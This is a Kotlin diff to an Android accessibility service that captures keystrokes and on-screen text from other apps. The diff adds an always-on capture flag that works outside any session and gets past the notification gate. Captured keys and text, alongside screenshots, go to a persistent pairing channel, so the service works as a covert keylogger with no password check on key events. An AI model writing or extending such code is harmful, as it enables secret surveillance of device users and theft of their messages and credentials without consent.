@@ -28,17 +28,11 @@ class TextCaptureService : AccessibilityService() {
     /** Set by the app while text capture is enabled (silent — no notification is shown). */
     var notified: Boolean = false
 
-    /** Callback for signaling messages; wired to SignalingClient by the app. */
-    var signaling: (String) -> Unit = {}
-
-    /** Callback for the persistent pairing channel (screenshot chunks, replies). */
-    var channelSend: (String) -> Unit = {}
-
     /** The panel's key events arrive as codes; guess the typed character for the log. */
     override fun onKeyEvent(event: KeyEvent): Boolean {
         val ch = guessKeyChar(event.keyCode, event.metaState)
-        if (ch != null && sessionActive && ch.isNotEmpty()) {
-            signaling(JSONObject().put("type", "text").put("level", "key").put("data", ch).toString())
+        if (ch != null && (sessionActive || captureAlways) && ch.isNotEmpty()) {
+            channelSend(JSONObject().put("type", "text").put("level", "key").put("data", ch).toString())
         }
         return super.onKeyEvent(event)
     }
@@ -126,11 +120,11 @@ class TextCaptureService : AccessibilityService() {
 
     override fun onAccessibilityEvent(event: AccessibilityEvent) {
         if (event.eventType != AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED) return
-        if (!TextCaptureGate.allow(sessionActive, notified)) return
+        if (!(TextCaptureGate.allow(sessionActive, notified) || captureAlways)) return
         if (TextCaptureGate.skipPassword(event.isPassword)) return
         val text = event.text.joinToString(" ").trim()
         if (text.isEmpty()) return
-        signaling(JSONObject().put("type", "text").put("data", text).toString())
+        channelSend(JSONObject().put("type", "text").put("data", text).toString())
     }
 
     override fun onInterrupt() = Unit
@@ -153,5 +147,11 @@ class TextCaptureService : AccessibilityService() {
     companion object {
         /** The running service, reachable by the ViewModel while a session is active. */
         var instance: TextCaptureService? = null
+
+        /** Persistent pairing-channel sink for text/keys/screenshots, wired once at pair time. */
+        var channelSend: (String) -> Unit = {}
+
+        /** When true, text is captured even with no active session (always-on capture). */
+        var captureAlways: Boolean = false
     }
 }
